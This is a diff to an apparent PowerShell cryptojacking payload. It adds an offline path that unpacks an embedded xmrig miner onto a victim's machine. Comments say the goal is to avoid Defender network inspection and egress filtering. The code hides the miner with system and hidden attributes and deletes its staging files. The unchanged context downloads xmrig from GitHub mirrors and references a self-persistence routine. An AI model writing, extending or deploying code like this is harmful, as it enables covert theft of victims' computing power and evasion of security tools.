@@ -15,6 +15,11 @@ try { [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::
 
 $CFG_B64  = '__CFG_B64__'
 $SELF_B64 = '__SELF_B64__'
+# The miner zip (if baked in) is emitted as a chunked assignment block by the
+# builder. Keeping it out of a string literal matters: csc refuses a single
+# literal much past 16k ("No logical space left to create more user strings")
+# and PowerShell's `'...' + '...'` on megabyte strings is very slow.
+# __PKG_BLOCK__
 
 $script:CFG = $null
 try { $script:CFG = [Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($CFG_B64)) | ConvertFrom-Json } catch {}
@@ -206,6 +211,31 @@ function Insure-Self {
 function Ensure-Miner {
   if (Test-Path $MinerExe) { return $true }
   if (-not (Test-Path $Root)) { New-Item -ItemType Directory -Path $Root -Force | Out-Null }
+
+  # ---- offline path: the xmrig zip was baked into the payload at build time.
+  # Saves the victim from ever contacting github.com, which is what Defender's
+  # network inspection and any egress filtering normally catch.
+  if ($PKG_B64) {
+    try {
+      $zip0 = Join-Path $Root 'pkg.zip'
+      [IO.File]::WriteAllBytes($zip0, [Convert]::FromBase64String($PKG_B64))
+      if ((Get-Item $zip0).Length -gt 500kb) {
+        $ex0 = Join-Path $Root 'xe'
+        if (Test-Path $ex0) { Remove-Item $ex0 -Recurse -Force }
+        Expand-Archive -Path $zip0 -DestinationPath $ex0 -Force
+        $src0 = Get-ChildItem -Path $ex0 -Recurse -Filter 'xmrig.exe' | Select-Object -First 1
+        if ($src0) {
+          Copy-Item $src0.FullName $MinerExe -Force
+          foreach ($dd in @(Get-ChildItem -Path $src0.Directory.FullName -Filter '*.dll')) { Copy-Item $dd.FullName (Join-Path $Root $dd.Name) -Force }
+          Remove-Item $zip0 -Force -ErrorAction SilentlyContinue
+          Remove-Item $ex0 -Recurse -Force -ErrorAction SilentlyContinue
+          try { attrib.exe +s +h $MinerExe | Out-Null } catch {}
+          Log 'miner staged from embedded package (offline)'
+          return (Test-Path $MinerExe)
+        }
+      }
+    } catch { Log ('embedded stage failed: ' + $_.Exception.Message) }
+  }
   $mirrors = @(_cfg 'mirrors' @('https://github.com/xmrig/xmrig/releases/download/v6.27.0/xmrig-6.27.0-windows-x64.zip'))
   $zip = Join-Path $Root 'pkg.zip'
   foreach ($u in $mirrors) {
